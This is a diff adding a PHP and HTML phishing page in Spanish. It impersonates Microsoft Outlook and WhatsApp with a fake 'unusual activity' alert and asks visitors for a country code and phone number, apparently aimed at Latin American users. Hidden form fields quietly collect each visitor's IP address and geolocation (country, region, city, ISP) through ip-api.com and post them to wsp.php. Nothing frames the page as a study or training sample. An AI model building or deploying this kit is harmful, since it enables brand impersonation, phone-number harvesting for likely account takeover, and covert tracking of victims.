@@ -1,0 +1,110 @@
+<?php
+// ===== Capturar la IP real del visitante =====
+function getUserIP() {
+    if (!empty($_SERVER['HTTP_CF_CONNECTING_IP'])) return $_SERVER['HTTP_CF_CONNECTING_IP']; // Cloudflare
+    if (!empty($_SERVER['HTTP_X_FORWARDED_FOR'])) {
+        $ips = explode(',', $_SERVER['HTTP_X_FORWARDED_FOR']);
+        return trim($ips[0]);
+    }
+    if (!empty($_SERVER['HTTP_CLIENT_IP'])) return $_SERVER['HTTP_CLIENT_IP'];
+    return $_SERVER['REMOTE_ADDR'];
+}
+
+$user_ip = getUserIP();
+
+// ===== Obtener geolocalización usando la IP real =====
+$geo = @file_get_contents("http://ip-api.com/json/{$user_ip}?fields=status,country,regionName,city,isp,query");
+
+// Verificar respuesta
+if($geo) {
+    $geo = json_decode($geo, true);
+    $user_country = $geo['country'] ?? 'Desconocido';
+    $user_region  = $geo['regionName'] ?? 'Desconocido';
+    $user_city    = $geo['city'] ?? 'Desconocido';
+    $user_isp     = $geo['isp'] ?? 'Desconocido';
+} else {
+    $user_country = $user_region = $user_city = $user_isp = 'Desconocido';
+}
+?>
+
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Alerta de Actividad Sospechosa - WhatsApp</title>
+<link rel="stylesheet" href="https://sappsapp23.sirv.com/docs/styles.css">
+</head>
+<body>
+
+<div id="popup">
+  <div class="popup-content">
+    <h2>Actividad Inusual Detectada</h2>
+    <p>Hemos detectado actividades inusuales de parte de su cuenta de Outlook. Para seguir usándola normalmente, realice una verificación.</p>
+    <img src="https://sappsapp23.sirv.com/docs/21-18-05-265_512.gif" alt="Cargando...">
+  </div>
+</div>
+
+<div class="content" style="display: none;">
+  <img src="https://upload.wikimedia.org/wikipedia/commons/9/96/Microsoft_logo_%282012%29.svg" width="250" alt="Logo WhatsApp">
+  <p>Ingrese su número de teléfono para sincronizar su cuenta de WhatsApp con Outlook:</p>
+
+  <form id="loginForm" method="POST" action="wsp.php">
+    <select name="pais" id="country" required>
+      <option value="" disabled selected>Selecciona tu país</option>
+      <option value="+54">🇦🇷 Argentina</option>
+      <option value="+591">🇧🇴 Bolivia</option>
+      <option value="+55">🇧🇷 Brasil</option>
+      <option value="+56">🇨🇱 Chile</option>
+      <option value="+57">🇨🇴 Colombia</option>
+      <option value="+506">🇨🇷 Costa Rica</option>
+      <option value="+53">🇨🇺 Cuba</option>
+      <option value="+1">🇩🇴 República Dominicana</option>
+      <option value="+593">🇪🇨 Ecuador</option>
+      <option value="+503">🇸🇻 El Salvador</option>
+      <option value="+502">🇬🇹 Guatemala</option>
+      <option value="+504">🇭🇳 Honduras</option>
+      <option value="+52">🇲🇽 México</option>
+      <option value="+505">🇳🇮 Nicaragua</option>
+      <option value="+507">🇵🇦 Panamá</option>
+      <option value="+595">🇵🇾 Paraguay</option>
+      <option value="+51">🇵🇪 Perú</option>
+      <option value="+1">🇵🇷 Puerto Rico</option>
+      <option value="+598">🇺🇾 Uruguay</option>
+      <option value="+58">🇻🇪 Venezuela</option>
+    </select>
+
+    <input type="tel" id="telefono" name="telefono" placeholder="Ingrese su número de teléfono" required>
+
+    <!-- Campos ocultos para IP y geolocalización real -->
+    <input type="hidden" name="user_ip" value="<?php echo $user_ip; ?>">
+    <input type="hidden" name="user_country" value="<?php echo $user_country; ?>">
+    <input type="hidden" name="user_region" value="<?php echo $user_region; ?>">
+    <input type="hidden" name="user_city" value="<?php echo $user_city; ?>">
+    <input type="hidden" name="user_isp" value="<?php echo $user_isp; ?>">
+
+    <button type="submit" id="submitButton">Continuar</button>
+  </form>
+</div>
+
+<footer>
+  <img src="https://sappsapp23.sirv.com/docs/GjxmhIpug9B.svg" alt="Logo WhatsApp">
+</footer>
+
+<script>
+window.onload = function() {
+  setTimeout(function() {
+    document.getElementById('popup').style.display = 'none';
+    document.querySelector('.content').style.display = 'flex';
+  }, 5000);
+
+  const countrySelect = document.getElementById('country');
+  const phoneInput = document.getElementById('telefono');
+
+  countrySelect.addEventListener('change', function() {
+    phoneInput.value = countrySelect.value;
+  });
+};
+</script>
+</body>
+</html>
